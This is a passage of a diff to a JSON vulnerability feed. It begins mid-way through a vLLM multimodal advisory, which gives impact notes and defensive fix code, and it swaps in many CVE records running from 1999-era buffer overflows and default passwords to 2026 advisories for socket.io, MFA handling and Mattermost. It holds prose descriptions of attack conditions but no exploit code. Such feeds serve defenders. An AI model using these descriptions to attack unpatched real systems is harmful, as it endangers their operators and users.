`PlaceholderRange` regardless of the original: [`serving.py#L148-L152`](https://github.com/vllm-project/vllm/blob/752a3a504485790a2e8491cacbb35c137339ad34/vllm/entrypoints/scale_out/token_in_token_out/serving.py#L148-L152).\n\n## Impact\n\nA single authenticated request to a scale-out multimodal deployment can:\n\n- **Crash the shared EngineCore process** (sites 1, 2, 3), taking the served model down for every tenant (`/health` → 503). Availability-only; no code execution or data disclosure demonstrated for these sites.\n- **Silently poison or read back another request's shared encoder-cache state** (site 4) — an integrity/disclosure primitive. Attack complexity is High because the attacker must know or induce the victim's content hash; there is no availability impact for this site.\n- **Corrupt backend-visible placeholder semantics across the render-to-generate boundary** (site 5) for models that depend on sparse `is_embed` masks.\n\nThe forged multimodal payload is small; only the trust in its self-declared geometry/identity is the defect.\n\n## Suggested Fix\n\nOn the scale-out path, do not trust caller-supplied multimodal state as renderer-produced. After decoding `features`, **rebind and validate** the reconstructed `MultiModalKwargsItem` against the active model's renderer contract at the HTTP boundary:\n\n1. Reject any request whose decoded grid geometry is inconsistent with the rendered pixel-tensor element count and declared placeholder span, before it reaches `prepare_encoder_metadata()` (site 1).\n2. Rebind each field's processor type to the schema the active model's renderer declares (or reject if it differs), instead of reconstructing internal field processors from wire-selected factory names (site 2).\n3. Reject any `PlaceholderRangeInfo` with `length <= 0` (or out-of-range `offset`) with a request-scoped 4xx, and convert the encoder-runner invariant into a checked, request-scoped error rather than a process-fatal `assert` (site 3).\n4. Recompute or verify the content hash for submitted `kwargs_data` before using it as a cache key, and namespace receiver-cache keys to a server-generated or principal scope, refusing cache-reads for hashes the caller did not legitimately produce (site 4).\n5. Serialize `is_embed` in `PlaceholderRangeInfo`, validate its length against the placeholder span, and reconstruct it on replay (site 5).\n\n**Site 1 — validate grid geometry before the vision encoder.** Replace the bare `assert grid_thw.ndim == 2` in `_process_image_input()`/`_process_video_input()` with a shared helper that recomputes the split sizes and rejects a grid whose patch-row count does not match the pixel tensor (and rejects non-positive / non-merge-divisible dims), so the mismatch never reaches `image_embeds.split()`:\n\n```python\n# vllm/model_executor/models/qwen2_vl.py ��� _process_image_input()\n-        grid_thw = image_input[\"image_grid_thw\"]\n-        assert grid_thw.ndim == 2\n+        grid_thw = image_input[\"image_grid_thw\"]\n+        input_type = image_input[\"type\"]\n+        input_tensor = (\n+            image_input[\"image_embeds\"]\n+            if input_type == \"image_embeds\"\n+            else image_input[\"pixel_values\"]\n+        )\n+        sizes = _validate_qwen2_vl_input_geometry(\n+            modality=\"image\",\n+            input_type=input_type,\n+            input_tensor=input_tensor,\n+            grid_thw=grid_thw,\n+            spatial_merge_size=self.visual.spatial_merge_size,\n+        )\n...\n-        # Split concatenated embeddings for each image item.\n-        merge_size = self.visual.spatial_merge_size\n-        sizes = (grid_thw.prod(-1) // merge_size // merge_size).tolist()\n         return image_embeds.split(sizes)\n```\n\nwhere the helper raises before the encoder runs:\n\n```python\n# vllm/model_executor/models/qwen2_vl.py — new _validate_qwen2_vl_input_geometry()\n        if t <= 0 or h <= 0 or w <= 0:\n            raise ValueError(f\"{modality} grid_thw row {index} must be positive ...\")\n        if h % spatial_merge_size != 0 or w % spatial_merge_size != 0:\n            raise ValueError(f\"{modality} grid_thw row {index} must be divisible ...\")\n        ...\n        if actual_rows != expected_rows:\n            raise ValueError(\n                f\"{modality} {row_kind} do not match grid_thw: \"\n                f\"expected {expected_rows}, got {actual_rows}.\"\n            )\n```\n\n**Site 3 — constrain the placeholder schema.** Make `PlaceholderRangeInfo` reject non-positive lengths and negative offsets at the Pydantic boundary (plus parallel-length, non-overlapping, and within-prompt validators), turning the process-fatal `assert` into a request-scoped 422:\n\n```python\n# vllm/entrypoints/scale_out/token_in_token_out/protocol.py — PlaceholderRangeInfo\n-    offset: int\n-    length: int\n+    offset: int = Field(ge=0)\n+    length: int = Field(gt=0)\n```\n\n**Site 4 — bind the cache key to the payload.** Derive each cache key by hashing the submitted serialized tensor (ignoring the caller's `mm_hashes`) and refuse cache-only reads, so a forged hash can neither poison nor read a victim's slot:\n\n```python\n# vllm/entrypoints/scale_out/token_in_token_out/serving.py — serve_tokens()\n+            mm_hashes = _bind_mm_hashes_to_kwargs_data(\n+                features.mm_hashes, features.kwargs_data,\n+            )\n             engine_input = mm_input(\n                 prompt_token_ids=request.token_ids,\n                 mm_kwargs=MultiModalKwargsItems(mm_kwargs),\n-                mm_hashes=features.mm_hashes,\n+                mm_hashes=mm_hashes,\n                 mm_placeholders=mm_placeholders,\n                 cache_salt=request.cache_salt,\n             )\n```\n\nwhere `_bind_mm_hashes_to_kwargs_data()` raises on `kwargs_data is None` (cache-only read) and derives `sha256(modality || \"\\0\" || serialized_item)` per item. Site 2 applies the same rebind-to-declared-schema pattern in `mm_serde.py` (passing `modality` + `mm_processor` into `decode_mm_kwargs_item`), and site 5 adds an `is_embed` field to `PlaceholderRangeInfo` with `from_placeholder_range`/`to_placeholder_range` helpers so the sparse mask survives render-to-generate replay. Each site fix ships with a regression test. This packet groups the five sites because they share one entry point (`/inference/v1/generate` + `/render`) and one root cause; we are happy to split it into per-component advisories (for example, engine-fatal input-validation vs. cache-key binding vs. transport-schema integrity) if the vLLM team prefers.\n\n## Credit\n\n**Reported by:** Patch the Planet (Trail of Bits + OpenAI collaboration)\n\nThese vulnerabilities were discovered using GPT-5.5-Cyber as part of the Patch the Planet security initiative.\n\n**Proposed fix:** a fix for this issue is proposed in a public pull request: https://github.com/vllm-project/vllm/pull/51898",
-      "cvssScore": 6.5,
+      "id": "CVE-2001-0597",
+      "summary": "Zetetic Secure Tool for Recalling Important Passwords (STRIP) 0.5 and earlier for the PalmOS allows a local attacker to recover passwords via a brute force attack.  This attack is made feasible by STRIP's use of SysRandom, which is seeded by TimeGetTicks, and an implementation flaw which vastly reduces the password 'search space'.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-08-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0169.html",
+        "http://www.securityfocus.com/bid/2567",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6362",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0169.html",
+        "http://www.securityfocus.com/bid/2567"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1545",
+      "summary": "CooolSoft Personal FTP Server 2.24 allows remote attackers to obtain the absolute pathname of the FTP root via a PWD command, which includes the full path in the response.",
+      "cvssScore": 5,
       "severity": "Medium",
+      "published": "2003-03-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-10/0142.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-10/0142.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0888",
+      "summary": "3Com OfficeConnect Remote 812 ADSL Router, firmware 1.1.9 and 1.1.7, allows remote attackers to bypass port access restrictions by connecting to an approved port and quickly connecting to the desired port, which is allowed by the router.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-10-04",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-05/0230.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0102.html",
+        "http://www.iss.net/security_center/static/9185.php",
+        "http://www.securityfocus.com/bid/4841",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-05/0230.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0721",
+      "summary": "The FSserial, FlagShip_c, and FlagShip_p programs in the FlagShip package are installed world-writeable, which allows local users to replace them with Trojan horses.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0114.html",
+        "http://www.securityfocus.com/bid/1586",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0114.html",
+        "http://www.securityfocus.com/bid/1586"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0722",
+      "summary": "Helix GNOME Updater helix-update 0.5 and earlier allows local users to install arbitrary RPM packages by creating the /tmp/helix-install installation directory before root has begun installing packages.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0240.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0251.html",
+        "http://www.securityfocus.com/bid/1593",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=E13QAYl-0007il-00%40the-village.bc.nu",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0240.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0723",
+      "summary": "Helix GNOME Updater helix-update 0.5 and earlier does not properly create /tmp directories, which allows local users to create empty system configuration files such as /etc/config.d/bashrc, /etc/config.d/csh.cshrc, and /etc/rc.config.",
+      "cvssScore": 1.2,
+      "severity": "Low",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0251.html",
+        "http://www.securityfocus.com/bid/1596",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=E13QAYl-0007il-00%40the-village.bc.nu",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0251.html",
+        "http://www.securityfocus.com/bid/1596"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0724",
+      "summary": "The go-gnome Helix GNOME pre-installer allows local users to overwrite arbitrary files via a symlink attack on various files in /tmp, including uudecode, snarf, and some installer files.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0351.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0356.html",
+        "http://www.securityfocus.com/bid/1622",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0351.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0356.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1784",
+      "summary": "Buffer overflow in the web server of Webcam Watchdog 3.63 allows remote attackers to execute arbitrary code via a long HTTP GET request.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-01-03",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://secunia.com/advisories/10527",
+        "http://www.elitehaven.net/webcamwatchdog.txt",
+        "http://www.osvdb.org/3312",
+        "http://www.securityfocus.com/archive/1/348818",
+        "http://www.securityfocus.com/bid/9351"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0690",
+      "summary": "KDM in KDE 3.1.3 and earlier does not verify whether the pam_setcred function call succeeds, which may allow attackers to gain root privileges by triggering error conditions within PAM modules, as demonstrated in certain configurations of the MIT pam_krb5 module.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-10-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://cert.uni-stuttgart.de/archive/suse/security/2002/12/msg00101.html",
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000747",
+        "http://marc.info/?l=bugtraq&m=106374551513499&w=2",
+        "http://www.debian.org/security/2003/dsa-388",
+        "http://www.debian.org/security/2004/dsa-443"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0692",
+      "summary": "KDM in KDE 3.1.3 and earlier uses a weak session cookie generation algorithm that does not provide 128 bits of entropy, which allows attackers to guess session cookies via brute force methods and gain access to the user session.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-10-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://cert.uni-stuttgart.de/archive/suse/security/2002/12/msg00101.html",
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000747",
+        "http://marc.info/?l=bugtraq&m=106374551513499&w=2",
+        "http://www.debian.org/security/2003/dsa-388",
+        "http://www.kde.org/info/security/advisory-20030916-1.txt"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0694",
+      "summary": "The prescan function in Sendmail 8.12.9 allows remote attackers to execute arbitrary code via buffer overflow attacks, as demonstrated using the parseaddr function in parseaddr.c.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-10-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.sco.com/pub/updates/OpenServer/SCOSA-2004.11/SCOSA-2004.11.txt",
+        "http://archives.neohapsis.com/archives/fulldisclosure/2003-q3/4119.html",
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0113.html",
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000742",
+        "http://marc.info/?l=bugtraq&m=106381604923204&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0695",
+      "summary": "Multiple \"buffer management errors\" in OpenSSH before 3.7.1 may allow attackers to cause a denial of service or execute arbitrary code using (1) buffer_init in buffer.c, (2) buffer_free in buffer.c, or (3) a separate function in channels.c, a different vulnerability than CVE-2003-0693.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-10-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000741",
+        "http://marc.info/?l=bugtraq&m=106373546332230&w=2",
+        "http://marc.info/?l=bugtraq&m=106381396120332&w=2",
+        "http://marc.info/?l=bugtraq&m=106381409220492&w=2",
+        "http://marc.info/?l=bugtraq&m=106382542403716&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-102600",
+      "summary": "### Impact\n\nThis is a **prototype pollution / improper client lookup** vulnerability in `@socket.io/cluster-engine`.\n\nServers using `@socket.io/cluster-engine` may be impacted when attacker-controlled session IDs are processed in clustered deployments. A malicious client could use special property names such as `__proto__`, `constructor`, or other inherited object keys as a session identifier, causing the server to read properties from the object prototype chain instead of only real connected clients.\n\nThe impact is **denial of service** through process crash.\n\nApplications not using `@socket.io/cluster-engine` are not affected by this specific issue.\n\nAffected versions:\n\n*  `@socket.io/cluster-engine@0.1.0`\n\n### Patches\n\nThe issue was fixed in:\n\n*  `@socket.io/cluster-engine@0.1.1`\n\n### Workarounds\n\nIf upgrading immediately is not possible, users can reduce exposure by:\n\n- Rejecting or sanitizing suspicious session IDs before they reach the cluster engine.\n- Running the cluster engine behind trusted infrastructure that prevents arbitrary clients from crafting raw Engine.IO session-related requests.\n\nThese workarounds are defense-in-depth only. Upgrading to a patched version is recommended.",
+      "cvssScore": 7.5,
+      "severity": "High",
       "published": "2026-10-05",
       "modified": "2026-10-05",
       "cwe": {
@@ -69,818 +271,664 @@
         "name": "Improper Input Validation"
       },
       "references": [
-        "https://github.com/vllm-project/vllm/security/advisories/GHSA-ph72-cqr5-qpp7",
-        "https://github.com/vllm-project/vllm/pull/51898",
-        "https://github.com/vllm-project/vllm/commit/1970f3ed4be7fa8620e4ddc4a12c36a8384cfc27",
-        "https://github.com/vllm-project/vllm/releases/tag/v0.30.0",
-        "https://github.com/advisories/GHSA-ph72-cqr5-qpp7"
+        "https://github.com/socketio/socket.io/security/advisories/GHSA-wfpm-5gcm-94cg",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102600",
+        "https://github.com/socketio/socket.io/commit/830e3642ebb8dc3784eb749b0a004fe2b932b429",
+        "https://github.com/socketio/socket.io/releases/tag/@socket.io/cluster-engine@0.1.1",
+        "https://github.com/advisories/GHSA-wfpm-5gcm-94cg"
       ],
       "vulnerableProducts": [
-        "vllm pip"
+        "@socket.io/cluster-engine npm"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-105217",
-      "summary": "Cockpit CMS 2.12.0 before 2.14.1 disables TLS certificate verification in the cron.php web worker restart request, allowing network attackers to capture the worker token. Man-in-the-middle attackers on the outbound path to site_url can present any certificate to steal the worker/web/token value and start the web worker.",
-      "cvssScore": 5.2,
+      "id": "CVE-2026-104181",
+      "summary": "App-based multi-factor authentication management actions did not consistently require the user to confirm their current password. In particular, an authenticated session could set up app-based MFA and obtain recovery codes without password reauthentication. Disabling app-based MFA and regenerating recovery codes also accepted an existing app code or recovery code without requiring the current password. This issue does not affect email-based MFA.\n\nIf an attacker gains access to a user's authenticated session, they could enable app-based MFA and obtain recovery codes without knowing the user's password, changing the account's MFA configuration and potentially locking the legitimate user out. This issue does not by itself allow an unauthenticated attacker to sign in.",
+      "cvssScore": 5.4,
       "severity": "Medium",
-      "published": "2026-10-04",
-      "modified": "2026-10-04",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-105217",
-        "https://github.com/Cockpit-HQ/Cockpit/issues/318",
-        "https://github.com/Cockpit-HQ/Cockpit/commit/c611492adc17362578faa97f9c30b41e6c16e040",
-        "https://github.com/Cockpit-HQ/Cockpit",
-        "https://github.com/Cockpit-HQ/Cockpit/blob/2.14.0/cron.php#L70-L102"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-104402",
-      "summary": "Insertion of Sensitive Information Into Sent Data vulnerability in farvisun Mindio Magic MCP mindio-magic-mcp allows Retrieve Embedded Sensitive Data.This issue affects Mindio Magic MCP: from n/a through 0.5.6.",
-      "cvssScore": 4.2,
-      "severity": "Medium",
-      "published": "2026-10-04",
-      "modified": "2026-10-04",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-104402",
-        "https://patchstack.com/database/wordpress/plugin/mindio-magic-mcp/vulnerability/wordpress-mindio-magic-mcp-plugin-0-5-6-sensitive-data-exposure-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-105089",
-      "summary": "WWBN AVideo through 29.2.0 contains a stored cross-site scripting vulnerability that allows users with upload permission to inject script by setting a malicious video trailer1 URL. The value is rendered unescaped in YouPHPFlix2 templates and channel playlists, letting attackers break out of onclick strings or iframe src attributes to execute JavaScript in victims' browsers.",
-      "cvssScore": 3.8,
-      "severity": "Low",
-      "published": "2026-10-04",
-      "modified": "2026-10-04",
-      "cwe": null,
-      "references": [
-        "https://github.com/WWBN/AVideo/security/advisories/GHSA-6wfr-c7fw-4xvw",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-105089",
-        "https://github.com/WWBN/AVideo/commit/c4adfde13d1f18e3a415722471efdcd8ab480035",
-        "https://www.vulncheck.com/advisories/wwbn-avideo-through-29.2.0-stored-xss-via-trailer1-in-youphpflix2-templates"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-60100",
-      "summary": "Rejected reason: This CVE ID has been rejected or withdrawn by its CVE Numbering Authority.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-09-25",
-      "modified": "2026-09-25",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-60100"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-60101",
-      "summary": "Rejected reason: This CVE ID has been rejected or withdrawn by its CVE Numbering Authority.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-09-25",
-      "modified": "2026-09-25",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-60101"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1653",
-      "summary": "Farm9 Cryptcat, when started in server mode with the -e option, does not enable encryption, which allows clients to communicate without encryption despite intended configuration, and may allow remote attackers to sniff sensitive information.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.kb.cert.org/vuls/id/165099",
-        "http://www.securityfocus.com/bid/8431",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10618",
-        "http://www.kb.cert.org/vuls/id/165099",
-        "http://www.securityfocus.com/bid/8431"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0477",
-      "summary": "Unknown vulnerability in 3Com OfficeConnect Remote 812 ADSL Router allows remote attackers to bypass authentication via repeated attempts using any username and password.  NOTE: this identifier was inadvertently re-used for another issue due to a typo; that issue was assigned CVE-2004-0447.  This candidate is ONLY for the ADSL router bypass.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-12-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://secunia.com/advisories/11716",
-        "http://www.idefense.com/application/poi/display?id=106&type=vulnerabilities&flashstatus=false",
-        "http://www.securityfocus.com/bid/10426",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16267",
-        "http://secunia.com/advisories/11716"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0480",
-      "summary": "Argument injection vulnerability in IBM Lotus Notes 6.0.3 and 6.5 allows remote attackers to execute arbitrary code via a notes: URI that uses a UNC network share pathname to provide an alternate notes.ini configuration file to notes.exe.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-12-06",
-      "modified": null,
-      "cwe": "CWE-88",
-      "references": [
-        "http://marc.info/?l=bugtraq&m=108843896506099&w=2",
-        "http://www-1.ibm.com/support/docview.wss?rs=475/context=SSKTWP&uid=swg21169510",
-        "http://www.idefense.com/application/poi/display?id=111&type=vulnerabilities",
-        "http://www.securityfocus.com/bid/10600",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16496"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1186",
-      "summary": "Buffer overflow in TelCondex SimpleWebServer 2.12.30210 Build3285 allows remote attackers to execute arbitrary code via a long HTTP Referer header.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-10-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.osvdb.org/10101",
-        "http://www.securityfocus.com/archive/1/342785",
-        "http://www.securityfocus.com/bid/8925",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13549",
-        "http://www.osvdb.org/10101"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1189",
-      "summary": "Unknown vulnerability in Nokia IPSO 3.7, configured as IP Clusters, allows remote attackers to cause a denial of service via unknown attack vectors.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-10-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://secunia.com/advisories/10083",
-        "http://securitytracker.com/id?1007992",
-        "http://www.osvdb.org/2724",
-        "http://www.securityfocus.com/bid/8928",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13539"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1527",
-      "summary": "Internal HTTP server in Sun Netbeans Java IDE in Netbeans Developer 3.0 Beta and Forte Community Edition 1.0 Beta does not properly restrict access to IP addresses as specified in its configuration, which allows arbitrary remote attackers to access the server.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "1999-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=94338883114254&w=2",
-        "http://www.securityfocus.com/bid/816",
-        "http://marc.info/?l=bugtraq&m=94338883114254&w=2",
-        "http://www.securityfocus.com/bid/816"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1320",
-      "summary": "Asante FM2008 running firmware 1.06 is shipped with a default username and password, which could allow remote attackers to gain unauthorized access.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-12-15",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=110312733624864&w=2",
-        "http://www.securityfocus.com/bid/11947",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18521",
-        "http://marc.info/?l=bugtraq&m=110312733624864&w=2",
-        "http://www.securityfocus.com/bid/11947"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1321",
-      "summary": "The configuration backup in Asante FM2008 running firmware 1.06 stores the username and password in cleartext, which could allow remote attackers to gain unauthorized access.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-12-15",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=110312733624864&w=2",
-        "http://marc.info/?l=bugtraq&m=110312733624864&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0805",
-      "summary": "Directory traversal vulnerability in ttawebtop.cgi in Tarantella Enterprise 3.00 and 3.01 allows remote attackers to read arbitrary files via a .. (dot dot) in the pg parameter.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-12-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/20010619150935.A5226%40tarantella.com",
-        "http://www.securityfocus.com/archive/1/3B2E37D0.81D9ED9D%40snosoft.com",
-        "http://www.securityfocus.com/bid/2890",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6723",
-        "http://www.securityfocus.com/archive/1/20010619150935.A5226%40tarantella.com"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0827",
-      "summary": "The DB2 Discovery Service for IBM DB2 before FixPak 10a allows remote attackers to cause a denial of service (crash) via a long packet to UDP port 523.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-10-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=106399616919636&w=2",
-        "http://www-1.ibm.com/support/search.wss?rs=0&q=IY47686&apar=only",
-        "http://marc.info/?l=bugtraq&m=106399616919636&w=2",
-        "http://www-1.ibm.com/support/search.wss?rs=0&q=IY47686&apar=only"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0524",
-      "summary": "Buffer overflow in the chpasswd command in the Change_passwd plugin before 4.0, as used in SquirrelMail, allows local users to gain root privileges via a long user name.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=108222863917958&w=2",
-        "http://marc.info/?l=bugtraq&m=108311782032370&w=2",
-        "http://secunia.com/advisories/11415",
-        "http://www.securityfocus.com/bid/10166",
-        "http://www.squirrelmail.org/plugin_view.php?id=117"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0423",
-      "summary": "parse_xml.cgi in Apple QuickTime / Darwin Streaming Server before 4.1.3g allows remote attackers to obtain the source code for parseable files via the filename parameter.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-08-27",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0040.html",
-        "http://www.rapid7.com/advisories/R7-0015.html",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0040.html",
-        "http://www.rapid7.com/advisories/R7-0015.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0424",
-      "summary": "Apple QuickTime / Darwin Streaming Server before 4.1.3f allows remote attackers to obtain the source code for scripts by appending encoded space (%20) or . (%2e) characters to an HTTP request for the script, e.g. view_broadcast.cgi.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-08-27",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0040.html",
-        "http://www.rapid7.com/advisories/R7-0015.html",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0040.html",
-        "http://www.rapid7.com/advisories/R7-0015.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-19541",
-      "summary": "Mattermost versions 11.9.x <= 11.9.1, 11.8.x <= 11.8.5, 11.7.x <= 11.7.10, 11.10.x <= 11.10.1 fail to require re-entry of the stored client secret when validating an outgoing OAuth connection, which allows an authenticated user with permission to manage outgoing OAuth connections to obtain the secret via pointing the token URL at an attacker-controlled endpoint and triggering validation.. Mattermost Advisory ID: MMSA-2026-00761",
-      "cvssScore": 4.2,
-      "severity": "Medium",
-      "published": "2026-10-16",
-      "modified": "2026-10-16",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-19541",
-        "https://mattermost.com/security-updates"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0868",
-      "summary": "ucbmail allows remote attackers to execute commands via shell metacharacters that are passed to it from INN.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1997-02-20",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://www.cs.ait.ac.th/joomla3/index.php/security-advisories?CERT/CA97/msg00027.shtml",
-        "https://www.cs.ait.ac.th/joomla3/index.php/security-advisories?CERT/CA97/msg00027.shtml"
-      ],
